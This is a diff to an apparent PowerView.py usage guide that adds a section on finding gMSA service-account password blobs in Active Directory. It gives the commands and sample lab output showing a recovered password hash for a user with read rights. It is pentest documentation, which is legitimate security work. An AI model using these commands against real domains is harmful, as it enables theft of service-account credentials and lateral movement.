@@ -2,6 +2,7 @@
 
 1. [Resource-based constrained (RBCD)](#resource-based-constrained-rbcd)
 2. [Relay Over Internet](#relay-over-internet)
+3. [gMSA](#gMSA)
 
 ### Resource-based constrained (RBCD)
 
@@ -120,3 +121,61 @@ PV >
 
 **References**
 - https://twitter.com/M4yFly/status/1745581076846690811
+
+### gMSA
+
+**Scenario:** You would like to search for gMSA password blobs and look for objects that have the permission to read the password.
+
+Using PowerView.py, run the following module to search for gMSA password blobs:
+
+- `Get-DomainGMSA` @ `Get-GMSA`
+
+1. User with permission to read the gMSA password
+
+```cs
+PV > Get-DomainGMSA 
+ObjectDnsHostname           : dc01.range.local
+ObjectSAN                   : gMSA01$
+ObjectSID                   : S-1-5-21-4230268830-1672891101-3322491368-3654
+PrincipallAllowedToRead     : RANGE\range.adm
+GMSAPassword                : 54908ce8beb44115cfb5b6a265af33f0
+```
+
+2. User without permission to read the gMSA password
+
+```cs
+PV > Get-GMSA 
+ObjectDnsHostname           : dc01.range.local
+ObjectSAN                   : gMSA01$
+ObjectSID                   : S-1-5-21-4230268830-1672891101-3322491368-3654
+PrincipallAllowedToRead     : RANGE\range.adm
+```
+
+- `Get-DomainComputer -GMSAPassword` 
+
+1. User with permission to read the gMSA password
+
+```cs
+PV > Get-DomainComputer -GMSAPassword 
+cn                                : gMSA01
+-------------------------------------------------
+msDS-ManagedPassword              : 54908ce8beb44115cfb5b6a265af33f0
+msDS-ManagedPasswordId            : AQAAAEtEU0sCAAAAagEAAA8AAAAHAAAARJ4Wx35yYF36Zi3036GfjgAAAAAYAAAAGAAAAFIAQQBOAEcARQAuAGwAbwBjAGEAbAAAAFIAQQBOAEcARQAuAGwAbwBjAGEAbAAAAA==
+msDS-ManagedPasswordInterval      : 2
+msDS-GroupMSAMembership           : RANGE\range.adm
+```
+
+2. User without permission to read the gMSA password
+
+```cs
+PV > Get-DomainComputer -GMSAPassword 
+cn                                : gMSA01
+-------------------------------------------------
+msDS-ManagedPasswordId            : AQAAAEtEU0sCAAAAagEAAA8AAAAHAAAARJ4Wx35yYF36Zi3036GfjgAAAAAYAAAAGAAAAFIAQQBOAEcARQAuAGwAbwBjAGEAbAAAAFIAQQBOAEcARQAuAGwAbwBjAGEAbAAAAA==
+msDS-ManagedPasswordInterval      : 2
+msDS-GroupMSAMembership           : RANGE\range.adm
+```
+
+**References**
+- https://github.com/aniqfakhrul/powerview.py/issues/87
+- https://support.imanami.com/knowledgebase/article/KA-01145/en-us
